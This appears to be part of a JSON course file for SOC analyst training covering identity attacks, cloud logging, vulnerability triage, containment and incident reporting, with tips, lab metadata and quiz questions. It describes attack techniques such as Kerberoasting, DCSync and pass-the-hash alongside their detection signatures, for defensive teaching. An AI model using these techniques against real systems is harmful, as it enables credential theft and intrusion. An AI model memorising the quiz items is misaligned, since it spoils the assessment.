+              "stats": {
+                "chars": 630,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            }
+          ],
+          "tips": [
+            {
+              "sourceId": "SOC-201/lesson/l2-06/tip/1",
+              "n": 1,
+              "text": "A quiet sandbox detonation is NOT an all-clear — modern malware sandboxes-detects and sandboxes-sleeps. Corroborate with TI, strings, and the delivery chain."
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-06/tip/2",
+              "n": 2,
+              "text": "When you catch ransomware encryption in progress, network isolation beats forensics. You cannot investigate an estate that finished encrypting."
+            }
+          ]
+        }
+      ],
+      "rewind": {
+        "sourceId": "SOC-201/quiz/rewind:l2-m2",
+        "id": "rewind:l2-m2",
+        "questions": [
+          {
+            "sourceId": "SOC-201/quiz/rewind:l2-m2/q1",
+            "n": 1,
+            "q": "A vendor report attributes a campaign to \"APT-41 or a proxy thereof\". How should you operationalize it?",
+            "options": [
+              "Block every IP ever linked to APT-41 in vendor history",
+              "Copy the TTPs into detections, cite attribution loosely",
+              "Ignore the report until attribution is legally confirmed",
+              "Treat it as confirmed ransomware and pre-position payment"
+            ],
+            "hint": "The attribution section gives a professional-skeptic rule for vendor claims."
+          },
+          {
+            "sourceId": "SOC-201/quiz/rewind:l2-m2/q2",
+            "n": 2,
+            "q": "You caught one stage of a malware delivery chain by hash. Why must you also hunt its \"neighbors\"?",
+            "options": [
+              "Hashes mutate on every execution, invalidating the caught one",
+              "Only the final payload ever touches disk or memory",
+              "Neighbors are always clean copies kept for redundancy",
+              "The caught hash is one stage — find what fetched it and what it dropped"
+            ],
+            "hint": "The delivery-chain section explains staged and fileless infections."
+          },
+          {
+            "sourceId": "SOC-201/quiz/rewind:l2-m2/q3",
+            "n": 3,
+            "q": "Ransomware encryption has been contained. What must you assume about the intrusion timeline?",
+            "options": [
+              "The actor was inside for weeks — hunt pre-encryption access, exfil, and credential theft",
+              "The attack began when the first file encrypted",
+              "Backups are safe by default once encryption stopped",
+              "Technical scoping now belongs to legal and communications"
+            ],
+            "hint": "The ransomware playbook reminds you encryption is not the beginning."
+          }
+        ]
+      }
+    },
+    {
+      "sourceId": "SOC-201/module/l2-m3",
+      "idx": 3,
+      "id": "l2-m3",
+      "title": "Identity, Cloud & Vulnerability Frontiers",
+      "blurb": "Kerberos abuse, token and MFA attacks, cloud control-plane monitoring, and how responders consume vulnerability data.",
+      "labTitle": "Scope an identity attack across the authentication plane",
+      "lab": {
+        "sourceId": "SOC-201/module/l2-m3/lab/L2-independent-auth-anomalies-intermediate-standard",
+        "level": "L2",
+        "levelTitle": "Incident Investigator — Correlation & Scoping",
+        "mode": "independent",
+        "modeName": "Independent Investigation",
+        "modeBlurb": "No step instructions. You choose which evidence to inspect, document findings and submit a conclusion.",
+        "difficulty": "intermediate",
+        "difficultyName": "Intermediate",
+        "difficultyBlurb": "Multiple related events, limited ambiguity.",
+        "length": "standard",
+        "lengthName": "Standard Investigation",
+        "lengthMinutes": "15–30 min",
+        "categories": [
+          {
+            "id": "auth-anomalies",
+            "name": "Authentication Anomalies",
+            "blurb": "Impossible travel, MFA fatigue, token abuse and first-time country sign-ins."
+          }
+        ]
+      },
+      "lessonIds": [
+        "l2-07",
+        "l2-08",
+        "l2-09"
+      ],
+      "lessons": [
+        {
+          "sourceId": "SOC-201/lesson/l2-07",
+          "id": "l2-07",
+          "title": "Identity attacks: Kerberos, tokens, MFA and OAuth",
+          "mins": 10,
+          "sections": [
+            {
+              "sourceId": "SOC-201/lesson/l2-07/section/1",
+              "n": 1,
+              "h": "Kerberos attacks on Active Directory",
+              "md": "**Kerberoasting**: request service tickets (any authenticated user can), crack them offline — weak service-account passwords fall in minutes; fix with 25+ char passwords/gMSA. **AS-REP roasting**: accounts with \"no pre-auth required\" leak crackable hashes. **Golden ticket**: forged TGT using the **KRBTGT** hash — total domain control until KRBTGT resets (twice!). **Silver ticket**: forged service ticket for targeted access. **DCSync**: mimicking DC replication to dump the entire credential database. Detection anchors: event 4769 with RC4 encryption for Kerberoasting, 4768/4769 anomalies, replication attempts from non-DC hosts.",
+              "stats": {
+                "chars": 634,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-07/section/2",
+              "n": 2,
+              "h": "Pass-the-hash and friends",
+              "md": "Windows authentication leaks reusable material: **Pass-the-Hash** (use the NTLM hash directly, no password needed), **Pass-the-Ticket** (stolen Kerberos tickets), **Overpass-the-hash** (hash → ticket). These are why \"reset the password\" alone does not evict an attacker — **active sessions and tickets must be revoked too**. Detection: NTLM logons (4624 type 3, NTLM protocol) from unusual hosts/workflows, especially toward servers; 4624 with logon process `NtLmSsp` at scale.",
+              "stats": {
+                "chars": 477,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-07/section/3",
+              "n": 3,
+              "h": "Impossible travel and session hijack",
+              "md": "The \"two countries in 8 minutes\" pattern usually means one of three things: stolen **session cookies** (infostealer output — MFA was never challenged because the session was already authenticated), credential + MFA fatigue, or a corporate VPN/proxy exit confusing geo. Investigation order: which auth method (session cookie = steal; password+MFA = fatigue/real compromise), device fingerprint vs known device, then session revocation, credential reset, MFA re-enrollment, and a search for the *originating* infostealer infection on the user's endpoints.",
+              "stats": {
+                "chars": 553,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-07/section/4",
+              "n": 4,
+              "h": "MFA fatigue and adversary-in-the-middle",
+              "md": "**MFA push bombing**: spam approval prompts until a user taps yes (or an org auto-approves). **AiTM phishing**: proxy pages (Evilginx-class) sit between user and the real login, harvesting the **session token** — password AND MFA pass and the attacker still owns the session. Defenses: number matching, phishing-resistant MFA (FIDO2/passkeys — bound to origin, un-phishable), conditional access. Detection from the SOC side: impossible-travel with session-cookie auth, new device fingerprints on privileged accounts, tokens used from hosting-ASNs.",
+              "stats": {
+                "chars": 547,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-07/section/5",
+              "n": 5,
+              "h": "Cloud identity: OAuth and consent abuse",
+              "md": "Modern identity attacks abuse **trust rather than passwords**: malicious OAuth apps granted \"read all mail/files\" via consent phishing; stolen tokens replayed from attacker infrastructure; dormant guest accounts reactivated. Red flags in Entra ID sign-in logs: `Low (or medium) risk` but new country + new device + hosting ASN; consent grants to apps with broad scopes (`Mail.Read`, `Files.Read.All`) and publisher unverified. Response: revoke tokens/sessions, disable the app grant, review mailbox rules and forwarding the app may have planted.",
+              "stats": {
+                "chars": 545,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-07/section/6",
+              "n": 6,
+              "h": "Identity incident response order",
+              "md": "The eviction sequence that actually works: (1) **revoke sessions/tokens first** (kills current access), (2) reset the password, (3) re-enroll MFA if token theft suspected, (4) audit and remove OAuth grants + mailbox rules/forwarding, (5) hunt for the origin (endpoint infostealer? phishing? AiTM?), (6) check what the identity touched while owned (mail, files, admin actions) — that is your breach scope. Doing (2) without (1) leaves the attacker comfortably inside the existing session.",
+              "stats": {
+                "chars": 487,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            }
+          ],
+          "tips": [
+            {
+              "sourceId": "SOC-201/lesson/l2-07/tip/1",
+              "n": 1,
+              "text": "Password reset alone does not evict an attacker — active sessions and Kerberos tickets survive it. Revoke sessions/tokens FIRST, then reset."
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-07/tip/2",
+              "n": 2,
+              "text": "Impossible travel authenticated by session cookie means infostealer. Pivot to hunting the endpoint for the stealer infection, not just the login anomaly."
+            }
+          ]
+        },
+        {
+          "sourceId": "SOC-201/lesson/l2-08",
+          "id": "l2-08",
+          "title": "Cloud security monitoring",
+          "mins": 9,
+          "sections": [
+            {
+              "sourceId": "SOC-201/lesson/l2-08/section/1",
+              "n": 1,
+              "h": "The shared responsibility inversion",
+              "md": "In cloud, the SOC monitors an **API surface** instead of (mostly) a network. Your telemetry is control-plane logs: **AWS CloudTrail** (every API call: who, from where, what action on which resource), **Azure Activity Log + Entra ID sign-in logs**, GCP Cloud Audit Logs. The novel cloud attack classes are mostly *identity and misconfiguration* abuse — because in cloud, a stolen credential is the new exploit.",
+              "stats": {
+                "chars": 409,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-08/section/2",
+              "n": 2,
+              "h": "The high-value events",
+              "md": "- `CreateAccessKey` / `CreateUser` / `AttachUserPolicy` / `PutRolePolicy` — persistence via new credentials\n- `ConsoleLogin` from unusual ASN/country — especially **root** (`<root_account>` should be quiet, MFA-enforced)\n- S3 `GetObject` bulk patterns / `PutBucketPolicy` public (`Principal: \"*\"`) — exposure and exfil\n- `UpdateLoginProfile` — attacker locking out the real user\n- Entra: `Add app ...` service principal with broad API permissions; consent grants\n- Disabled CloudTrail (`StopLogging`/DeleteTrail) — a page-worthy event by itself",
+              "stats": {
+                "chars": 544,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 6,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-08/section/3",
+              "n": 3,
+              "h": "Cloud attack patterns worth memorizing",
+              "md": "**Credential compromise → key abuse from outside**: access keys leak (GitHub commits, infostealers), then scripted API calls from hosting providers (no MFA on API keys!). **Consent phishing**: malicious OAuth app granted tenant-wide data access. **Public storage exposure**: buckets/storage misconfigured public, found by scanners within *hours*. **Cryptojacking**: stolen credentials launch GPU instances. **Cross-account pivot**: compromised vendor account assumed-role into yours. Each has a distinct log signature in the list above.",
+              "stats": {
+                "chars": 536,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-08/section/4",
+              "n": 4,
+              "h": "Guardrails the SOC relies on",
+              "md": "Cloud defense-in-depth that your alerts sit on top of: **IAM least privilege** (no wildcard policies), **MFA everywhere** (especially break-glass), guardrails like SCPs/conditional access, **CIS benchmark** configuration baselines, and CSPM tooling flagging public exposure. When you investigate a cloud alert, the fastest context is \"what *should* this identity do?\" — the policy document — versus what the logs show it *doing*.",
+              "stats": {
+                "chars": 429,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-08/section/5",
+              "n": 5,
+              "h": "Investigation workflow for cloud incidents",
+              "md": "(1) Identify the identity (IAM user? role? service principal?) and its legitimate baseline; (2) pull the full activity timeline for that identity (CloudTrail/Entra filtered by principal); (3) identify affected resources (what was read/created/modified — quantify data accessed); (4) contain: revoke keys (note: access keys can be *deactivated*, preserving evidence, before deletion), revoke sessions, quarantine resources; (5) root-cause the credential leak (repo scan, phishing, insider); (6) harden: policies, guardrails, detections from the TTPs observed.",
+              "stats": {
+                "chars": 558,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            }
+          ],
+          "tips": [
+            {
+              "sourceId": "SOC-201/lesson/l2-08/tip/1",
+              "n": 1,
+              "text": "CloudTrail `StopLogging` or trail deletion is page-worthy on its own — attackers disable the camera before acting."
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-08/tip/2",
+              "n": 2,
+              "text": "Deactivate stolen access keys first (preserves evidence), delete later. And assume any key committed to a repo is burned — rotate immediately."
+            }
+          ]
+        },
+        {
+          "sourceId": "SOC-201/lesson/l2-09",
+          "id": "l2-09",
+          "title": "Vulnerability management for responders",
+          "mins": 8,
+          "sections": [
+            {
+              "sourceId": "SOC-201/lesson/l2-09/section/1",
+              "n": 1,
+              "h": "The triage stack: CVSS, EPSS, KEV",
+              "md": "**CVSS** scores technical severity (0–10) but is context-blind — a 9.8 on an unreachable internal service is paperwork. **EPSS** gives the *probability* of exploitation in the wild in the next 30 days — a better ranker. **KEV** (CISA Known Exploited Vulnerabilities catalog) is ground truth: being actively exploited *now*. Working priority order: **KEV > high-EPSS > high-CVSS on exposed assets > everything else**. A 7.2 KEV outranks a 9.8 non-KEV every single time.",
+              "stats": {
+                "chars": 468,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-09/section/2",
+              "n": 2,
+              "h": "Exposure changes everything",
+              "md": "The same CVE on an internet-facing exchange server and on a lab VM are different incidents. Triage questions: is the asset **internet-exposed** (check egress/ingress maps, external scan data)? does it hold or access **sensitive data**? is there a **workaround/mitigation** (virtual patching at WAF, feature disable) while the patch schedules? Asset criticality + exposure + exploitability = response priority, and it feeds who gets paged.",
+              "stats": {
+                "chars": 438,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-09/section/3",
+              "n": 3,
+              "h": "Vulnerability-driven incidents",
+              "md": "When exploitation of a specific CVE is *detected* (not just patched), the workflow shifts to incident response: contain the exploited host, hunt for the exploitation signature across the estate (specific URIs/user-agents for web exploits; process chains for local privilege escalation), assume persistence until proven otherwise, and treat applied patches as *eradication*, not the finish line. Patching evicts the *vulnerability*; only investigation evicts the *intruder*.",
+              "stats": {
+                "chars": 473,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-09/section/4",
+              "n": 4,
+              "h": "Working with IT and scanners",
+              "md": "The SOC's role in the vulnerability program: validate scanner noise (auth vs unauth scans cause FPs), correlate \"vulnerable asset\" lists with exposure data, escalate KEV-infra cases with response deadlines, and — the high-value L2 contribution — report **detection coverage** for top CVEs: \"if someone exploits this, do we alert?\" A vulnerability nobody can detect being exploited is a leap of faith.",
+              "stats": {
+                "chars": 400,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-09/section/5",
+              "n": 5,
+              "h": "Zero-days and emergency response",
+              "md": "When a zero-day lands in the news cycle (vendor advisory, CISA emergency directive): (1) inventory exposure — *do we run the affected versions?* — within hours, not weeks; (2) apply mitigations (WAF rules, feature disable, network blocks on exploit signatures); (3) hunt retroactively — the zero-day may have been used *before* disclosure (check for the exploit IOCs over the past months of logs); (4) track patch progress to closure. This loop is the SOC at its most visible to executives.",
+              "stats": {
+                "chars": 490,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            }
+          ],
+          "tips": [
+            {
+              "sourceId": "SOC-201/lesson/l2-09/tip/1",
+              "n": 1,
+              "text": "KEV beats CVSS. A 7.5 in the Known Exploited Vulnerabilities catalog is a bigger emergency than a 9.8 that has never been seen in the wild."
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-09/tip/2",
+              "n": 2,
+              "text": "Patching removes the vulnerability, not the intruder. Any confirmed exploit requires an investigation for persistence and follow-on activity."
+            }
+          ]
+        }
+      ],
+      "rewind": {
+        "sourceId": "SOC-201/quiz/rewind:l2-m3",
+        "id": "rewind:l2-m3",
+        "questions": [
+          {
+            "sourceId": "SOC-201/quiz/rewind:l2-m3/q1",
+            "n": 1,
+            "q": "Why must session/token revocation precede the password reset in an identity compromise?",
+            "options": [
+              "Revocation forces MFA re-enrollment automatically",
+              "Password resets invalidate all active sessions instantly",
+              "Active sessions and tickets survive a reset — revocation kills current access",
+              "The order is stylistic; both steps are equivalent"
+            ],
+            "hint": "The identity-response section numbers the eviction sequence explicitly."
+          },
+          {
+            "sourceId": "SOC-201/quiz/rewind:l2-m3/q2",
+            "n": 2,
+            "q": "CloudTrail shows deploy-bot (never an admin) running CreateUser, CreateAccessKey, and AttachUserPolicy at 03:00 UTC. What does this pattern most indicate?",
+            "options": [
+              "Persistence via newly minted credentials and privileges",
+              "A cost-optimization job resizing instances",
+              "Routine access-key rotation on schedule",
+              "A misfired deployment pipeline retry"
+            ],
+            "hint": "The high-value cloud events list groups these API calls under one purpose."
+          },
+          {
+            "sourceId": "SOC-201/quiz/rewind:l2-m3/q3",
+            "n": 3,
+            "q": "A zero-day RCE in internet-facing software hits the news. What is the first task within hours?",
+            "options": [
+              "Patch every asset in the estate blindly",
+              "Inventory exposure — do we run the affected versions anywhere?",
+              "Wait for the vendor's complete advisory before acting",
+              "Hunt only forward from the disclosure timestamp"
+            ],
+            "hint": "The zero-day section sequences the emergency-response loop."
+          }
+        ]
+      }
+    },
+    {
+      "sourceId": "SOC-201/module/l2-m4",
+      "idx": 4,
+      "id": "l2-m4",
+      "title": "Containment, Eradication & Reporting",
+      "blurb": "Choose proportionate containment, drive eradication and recovery, and write incident documentation stakeholders can act on.",
+      "labTitle": "Drive a ransomware incident through containment and recovery",
+      "lab": {
+        "sourceId": "SOC-201/module/l2-m4/lab/L2-ir-ransomware-intermediate-standard",
+        "level": "L2",
+        "levelTitle": "Incident Investigator — Correlation & Scoping",
+        "mode": "ir",
+        "modeName": "Incident Response Exercise",
+        "modeBlurb": "One multi-stage incident: correlate the campaign, scope it, contain it and run the response decisions.",
+        "difficulty": "intermediate",
+        "difficultyName": "Intermediate",
+        "difficultyBlurb": "Multiple related events, limited ambiguity.",
+        "length": "standard",
+        "lengthName": "Standard Investigation",
+        "lengthMinutes": "15–30 min",
+        "categories": [
+          {
+            "id": "ransomware",
+            "name": "Ransomware & Destructive Activity",
+            "blurb": "Canary triggers, shadow-copy deletion, mass encryption — the highest-stakes endpoint cases."
+          }
+        ]
+      },
+      "lessonIds": [
+        "l2-10",
+        "l2-11"
+      ],
+      "lessons": [
+        {
+          "sourceId": "SOC-201/lesson/l2-10",
+          "id": "l2-10",
+          "title": "Containment, eradication and recovery",
+          "mins": 9,
+          "sections": [
+            {
+              "sourceId": "SOC-201/lesson/l2-10/section/1",
+              "n": 1,
+              "h": "Containment decisions: speed vs evidence",
+              "md": "Containment choices trade blast-radius against evidence loss. **Network isolation** (EDR containment, switch port, security group) stops spread while preserving disk/memory — the default. **Power-off** destroys memory evidence (encryption keys, injected code) — reserve for ransomware actively encrypting or destructive attacks. **Account disable** halts identity abuse but tips the attacker that they are seen. Document the decision + rationale + timestamp for each action: in the post-incident review, the containment timeline is the spine of the story.",
+              "stats": {
+                "chars": 555,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-10/section/2",
+              "n": 2,
+              "h": "Systematic containment for confirmed compromise",
+              "md": "A confirmed endpoint compromise triggers: isolate host → capture volatile data (if forensics-capable) → block C2 IOCs (domain, IP, JA3) at proxy/DNS/firewall → hunt those IOCs fleet-wide → identify and reset compromised credentials → purge persistence (tasks, services, Run keys, WMI subs). For identity compromise: revoke tokens/sessions → reset → re-enroll MFA → audit OAuth grants and mailbox rules. For email campaigns: purge + block + recipient sweep (opened/clicked/submitted).",
+              "stats": {
+                "chars": 483,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-10/section/3",
+              "n": 3,
+              "h": "Eradication: removing the root cause",
+              "md": "Eradication means the attacker's *mechanism of return* is gone: every persistence point removed, every exploited vulnerability patched or mitigated, every dropped tool located (by hash **and behavior**), and stolen credentials rotated. The question that gates exit from eradication: *\"if the attacker still had their stolen key, could they get back in?\"* If yes, you are not done. Cross-reference: persistence found on patient zero → sweep the same technique across all plausible targets.",
+              "stats": {
+                "chars": 488,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-10/section/4",
+              "n": 4,
+              "h": "Rebuild vs clean",
+              "md": "Industry answer for endpoints: **rebuild (reimage) compromised hosts** — the cost of missing one implant on a \"cleaned\" box exceeds the cost of an hour of reimaging. Cleaning is acceptable only for clearly-bounded cases (a browser commodity infection fully removed by EDR quarantine, with corroborating clean telemetry). Servers have different math (business criticality, rebuild complexity) — that decision belongs to IR leadership with your evidence in hand. When in doubt, rebuild; when rebuilding is impossible, forensic-grade verification.",
+              "stats": {
+                "chars": 544,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-10/section/5",
+              "n": 5,
+              "h": "Recovery and the recurrence watch",
+              "md": "Recovery restores service *under monitoring*: systems rejoin production, data restored from clean backups, and heightened detections watch the attacker's known TTPs for weeks. Set explicit **recurrence indicators** (C2 domains, accounts, tools) with alert thresholds; agree the watch period (30–90 days) up front. The incident formally closes when the watch expires clean — not when the services come back.",
+              "stats": {
+                "chars": 406,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-10/section/6",
+              "n": 6,
+              "h": "Writing the incident report",
+              "md": "The final deliverable: executive summary (what happened, business impact, in plain language), timeline (all times UTC, sourced), scope (assets/users/data), root cause and entry vector, what worked/failed in detection and response, and a numbered remediation plan with owners and deadlines. Write it so a non-technical executive can read page one, and a peer analyst can reconstruct your investigation from the rest. This document outlives the incident — audits, insurers, and courts may read it.",
+              "stats": {
+                "chars": 495,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            }
+          ],
+          "tips": [
+            {
+              "sourceId": "SOC-201/lesson/l2-10/tip/1",
+              "n": 1,
+              "text": "Default containment is network isolation — it stops the attack but preserves memory evidence. Power-off is for ransomware actively encrypting, almost nothing else."
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-10/tip/2",
+              "n": 2,
+              "text": "The eradication exit question: \"if the attacker still had their stolen key, could they get back in?\" Yes = not done."
+            }
+          ]
+        },
+        {
+          "sourceId": "SOC-201/lesson/l2-11",
+          "id": "l2-11",
+          "title": "Incident documentation and stakeholder communication",
+          "mins": 8,
+          "sections": [
+            {
+              "sourceId": "SOC-201/lesson/l2-11/section/1",
+              "n": 1,
+              "h": "The timeline is the investigation",
+              "md": "Every incident report is anchored by a **timeline**: timestamp (UTC), event, evidence source, confidence. Build it *as you go*, not at the end — memory is a lossy log store. Each entry cites its source (alert ID, log query, EDR event), and disputed facts are marked with confidence levels (confirmed / assessed / suspected). The timeline forces discipline: gaps in it are gaps in coverage or understanding, and they surface as \"what happened between 02:14 and 03:40?\" — the questions that matter.",
+              "stats": {
+                "chars": 496,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-11/section/2",
+              "n": 2,
+              "h": "Audiences and their languages",
+              "md": "| Audience | They need | Your register |\n| --- | --- | --- |\n| SOC peers | IOCs, queries, artifacts | Technical, complete |\n| IR lead | Phase, scope, next actions | Operational |\n| Executives | Business impact, risk, decisions | Plain, no acronyms |\n| Legal/insurance | Facts, times, evidence custody | Precise, neutral |\n| Users | What to do, by when | Short, kind, zero blame |\nOne incident, five translations. The executive version answers three questions: are we ok, will we be ok, and what does it cost?",
+              "stats": {
+                "chars": 508,
+                "codeBlocks": 0,
+                "tables": 1,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-11/section/3",
+              "n": 3,
+              "h": "Status updates during a live incident",
+              "md": "Cadence beats completeness: a brief update on a fixed rhythm (e.g. every 30–60 min for a major incident) even when it says \"still scoping, no change\". Format: what we know / what we are doing / what we need / next update time. Never let silence create a vacuum — vacuums get filled by rumor, and rumor reaches executives first. All incident comms belong in the designated channel (war room chat), never scattered across DMs.",
+              "stats": {
+                "chars": 424,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-11/section/4",
+              "n": 4,
+              "h": "Evidence handling basics",
+              "md": "Even mid-incident, evidence discipline starts: capture **copies** (logs exported, memory images, disk images) with timestamps and hashes; record who handled what and when (chain of custody); store in the incident evidence repository; never work on originals. Cases sometimes become legal matters months later — a report that cannot cite preserved evidence collapses exactly when it matters most. The habit costs minutes; the omission can cost the case.",
+              "stats": {
+                "chars": 452,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-11/section/5",
+              "n": 5,
+              "h": "The post-incident review that actually changes things",
+              "md": "Run it **blameless** within days while memory is fresh: timeline walkthrough, detection performance (what fired, what was missed, how long each phase took), response quality, and — the part that changes the future — **action items with owners and dates**: new detections, log-source fixes, patch/process changes. Review the action items at 30/90 days. A post-incident review without tracked follow-through is theater.",
+              "stats": {
+                "chars": 417,
+                "codeBlocks": 0,
+                "tables": 0,
+                "bullets": 0,
+                "subHeadings": 0
+              }
+            }
+          ],
+          "tips": [
+            {
+              "sourceId": "SOC-201/lesson/l2-11/tip/1",
+              "n": 1,
+              "text": "Build the incident timeline as you investigate, not at the end. Each line: UTC timestamp + event + evidence source + confidence."
+            },
+            {
+              "sourceId": "SOC-201/lesson/l2-11/tip/2",
+              "n": 2,
+              "text": "During a major incident, a \"no change, still scoping, next update in 60 min\" message is worth sending. Silence breeds rumor, and rumor outruns truth."
+            }
+          ]
+        }
+      ],
+      "rewind": {
+        "sourceId": "SOC-201/quiz/rewind:l2-m4",
+        "id": "rewind:l2-m4",
+        "questions": [
+          {
+            "sourceId": "SOC-201/quiz/rewind:l2-m4/q1",
+            "n": 1,
+            "q": "Ransomware is actively encrypting a file server. Which containment action is justified despite destroying memory evidence?",
+            "options": [
+              "Network isolation via EDR containment",
+              "Disabling the compromised user account",
+              "Blocking the C2 domain at the firewall",
+              "Powering off the host to stop encryption"
+            ],
+            "hint": "The containment-decisions section maps each action to its evidence cost."
+          },
+          {
+            "sourceId": "SOC-201/quiz/rewind:l2-m4/q2",
+            "n": 2,
+            "q": "Why do most IR teams default to reimaging compromised endpoints instead of cleaning them?",
+            "options": [
+              "Reimaging is faster than running a full antivirus scan",
+              "The cost of missing one implant exceeds the cost of an hour of reimaging",
+              "Cleaning voids vendor support warranties",
+              "Cleaned hosts cannot be monitored afterwards"
+            ],
+            "hint": "The rebuild-vs-clean section compares the cost of a missed implant."
+          },
+          {
+            "sourceId": "SOC-201/quiz/rewind:l2-m4/q3",
+            "n": 3,
+            "q": "What component of a post-incident review actually changes future outcomes?",
+            "options": [
+              "The blameless tone set by the facilitator",
+              "Archiving the war-room chat transcript",
+              "Action items with owners and dates, reviewed at 30/90 days",
+              "Reading the full timeline aloud to attendees"
+            ],
+            "hint": "The post-incident review section names the part that must be tracked."
+          }
+        ]
+      }
+    }
+  ],
+  "standaloneLessons": [],
+  "capstone": {
+    "sourceId": "SOC-201/capstone",
+    "title": "SOC-201 Capstone — Full Intrusion Investigation",
+    "blurb": "A multi-stage intrusion with no step guidance. Correlate alerts across sources, reconstruct the attack chain, scope the compromise and justify every response decision.",
+    "lab": {
+      "sourceId": "SOC-201/capstone/lab/L2-ir-multi-stage+ransomware-advanced-full",
+      "level": "L2",
+      "levelTitle": "Incident Investigator — Correlation & Scoping",
+      "mode": "ir",
+      "modeName": "Incident Response Exercise",
+      "modeBlurb": "One multi-stage incident: correlate the campaign, scope it, contain it and run the response decisions.",
+      "difficulty": "advanced",
+      "difficultyName": "Advanced",
+      "difficultyBlurb": "Incomplete evidence, competing hypotheses, cross-source correlation.",
+      "length": "full",
+      "lengthName": "Full Incident",
+      "lengthMinutes": "30–60 min",
+      "categories": [
+        {
+          "id": "multi-stage",
+          "name": "Multi-Stage Attack Campaigns",
+          "blurb": "Full intrusion chains: recon → access → execution → C2 → impact."
+        },
+        {
+          "id": "ransomware",
+          "name": "Ransomware & Destructive Activity",
+          "blurb": "Canary triggers, shadow-copy deletion, mass encryption — the highest-stakes endpoint cases."
+        }
+      ]
+    }
+  },
+  "knowledgeChecks": [
+    {
+      "sourceId": "SOC-201/quiz/lesson:l2-01",
+      "id": "lesson:l2-01",
+      "questions": [
+        {
+          "sourceId": "SOC-201/quiz/lesson:l2-01/q1",
+          "n": 1,
+          "q": "Sysmon Event 10 shows winword.exe opening lsass.exe with grantedAccess 0x1010. What should you conclude?",
+          "options": [
+            "Word is refreshing its spelling dictionary",
+            "The OS is compressing memory pools",
+            "Credential dumping — likely mimikatz-family tooling",
+            "A .NET optimization service scanning processes"
+          ],
+          "hint": "The credential-theft section ranks this exact event as severity-changing."
+        },
+        {
+          "sourceId": "SOC-201/quiz/lesson:l2-01/q2",
+          "n": 2,
+          "q": "You must write a one-line detection for LOLBin abuse. Which signature catches most of it?",
+          "options": [
+            "System binaries performing network operations",
+            "Unsigned drivers loading at boot time",
+            "Registry Run-key values changing hourly",
+            "Spikes in scripting-host CPU usage"
+          ],
+          "hint": "The LOLBins section condenses detection into a pairing of two Sysmon event IDs."
+        }
+      ]
+    },
+    {
+      "sourceId": "SOC-201/quiz/lesson:l2-02",
+      "id": "lesson:l2-02",
+      "questions": [
+        {
+          "sourceId": "SOC-201/quiz/lesson:l2-02/q1",
+          "n": 1,
